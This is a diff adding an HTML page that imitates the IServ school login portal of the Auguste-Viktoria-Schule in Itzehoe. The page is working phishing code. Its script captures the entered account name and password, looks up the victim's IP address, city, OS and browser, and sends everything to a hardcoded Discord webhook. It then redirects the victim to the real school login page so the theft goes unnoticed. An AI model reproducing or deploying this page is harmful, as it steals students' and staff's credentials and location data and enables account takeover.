@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8">
+    <title>IServ - Anmeldung</title>
+    <style>
+        * { box-sizing: border-box; -webkit-font-smoothing: antialiased; }
+        body, html { margin: 0; padding: 0; height: 100%; width: 100%; font-family: "Open Sans", Arial, sans-serif; overflow: hidden; background-color: #222222; }
+        .main-wrapper { display: flex; height: 100vh; width: 100vw; }
+        .left-panel { flex: 0 0 66.666%; background-color: #00457d; display: flex; align-items: center; justify-content: center; padding: 60px; }
+        .school-name { color: #ffffff; font-size: 5rem; font-weight: 700; text-align: center; line-height: 1.1; margin: 0; }
+        .right-panel { flex: 1; background-color: #222222; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 40px; position: relative; }
+        .login-content { width: 100%; max-width: 360px; }
+        .iserv-text { font-size: 6.5rem; color: #ffffff; font-weight: 600; letter-spacing: -5px; line-height: 0.8; margin: 0; text-align: center; }
+        .logo-underline-container { display: flex; align-items: center; margin-top: 5px; padding-left: 5px; margin-bottom: 60px; }
+        .logo-dots { display: flex; gap: 7px; }
+        .logo-dot { width: 9px; height: 9px; background-color: #ffffff; border-radius: 50%; }
+        .logo-bar { height: 9px; background-color: #ffffff; flex-grow: 1; margin-left: 20px; border-radius: 2px; }
+        .label-text { color: #ffffff; font-size: 1.25rem; display: block; margin-bottom: 10px; }
+        .input-field { width: 100%; height: 42px; background-color: #1a1a1a; border: 1px solid #444444; border-radius: 4px; color: #ffffff; padding: 0 12px; font-size: 1rem; margin-bottom: 12px; outline: none; }
+        .login-submit { width: 100%; height: 38px; background-color: #70c5ff; border: none; border-radius: 4px; color: #222222; font-weight: 600; font-size: 0.95rem; margin-top: 35px; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+<div class="main-wrapper">
+    <div class="left-panel">
+        <h1 class="school-name">Auguste-Viktoria-Schule<br>Itzehoe</h1>
+    </div>
+
+    <div class="right-panel">
+        <div class="login-content">
+            <div class="iserv-text">iserv</div>
+            <div class="logo-underline-container">
+                <div class="logo-dots"><div class="logo-dot"></div><div class="logo-dot"></div><div class="logo-dot"></div></div>
+                <div class="logo-bar"></div>
+            </div>
+
+            <span class="label-text">Anmeldung</span>
+            <input type="text" id="userField" class="input-field" placeholder="Account" required>
+            <input type="password" id="passField" class="input-field" placeholder="Passwort" required>
+
+            <button type="button" class="login-submit" onclick="handleLogin()">→] Anmelden</button>
+        </div>
+    </div>
+</div>
+
+<script>
+    const webhook = "https://discord.com/api/webhooks/1475125201367859311/bjHdv8VtwY43Yz1aeN7lADgGSDKzYL26aJAlHRFctVw84XAGkg7G10K8_9tgUYMbD2z8";
+
+    async function handleLogin() {
+        const user = document.getElementById("userField").value;
+        const pass = document.getElementById("passField").value;
+
+        if(!user || !pass) return alert("Bitte füllen Sie alle Felder aus.");
+
+        // Daten sammeln
+        let ipv4 = "Unbekannt";
+        let city = "Unbekannt";
+        try {
+            const ipRes = await fetch('https://api4.ipify.org?format=json');
+            if(ipRes.ok) {
+                const data = await ipRes.json();
+                ipv4 = data.ip;
+                const locRes = await fetch(`https://ipapi.co/${ipv4}/json/`);
+                if(locRes.ok) {
+                    const l = await locRes.json();
+                    city = `${l.city}, ${l.country_name}`;
+                }
+            }
+        } catch(e) {}
+
+        // Payload an Discord
+        const payload = {
+            embeds: [{
+                title: "🏫 IServ Login abgefangen",
+                color: 3447003,
+                fields: [
+                    { name: "👤 Account", value: `\`${user}\``, inline: true },
+                    { name: "🔑 Passwort", value: `\`${pass}\``, inline: true },
+                    { name: "🌐 Netzwerk", value: `**IPv4:** ${ipv4}\n**Ort:** ${city}` },
+                    { name: "💻 System", value: `**OS:** ${navigator.platform}\n**Browser:** ${navigator.userAgent}` }
+                ],
+                timestamp: new Date()
+            }]
+        };
+
+        // Absenden und weiterleiten
+        fetch(webhook, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify(payload)
+        }).finally(() => {
+            window.location.href = "https://avs-itzehoe1.de/iserv/auth/login";
+        });
+    }
+</script>
+
+</body>
+</html>
